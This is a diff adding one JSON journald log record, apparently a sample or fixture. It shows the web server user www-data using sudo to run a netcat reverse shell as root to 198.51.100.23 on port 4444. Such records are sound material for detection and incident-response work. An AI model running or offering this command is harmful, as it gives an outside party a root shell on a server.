@@ -1,0 +1,13 @@
+{
+  "timestamp": "2026-12-19T02:48:20Z",
+  "event_id": "journal:1a2d5a3c94e17b06f8d2c5e1",
+  "source": "journald",
+  "host": "vps",
+  "identifier": "sudo",
+  "unit": "apache2.service",
+  "pid": 60388,
+  "message": "sudo[60388]: www-data : TTY=unknown ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/nc -e /bin/sh 198.51.100.23 4444",
+  "uid": 0,
+  "comm": "sudo",
+  "transport": "syslog"
+}
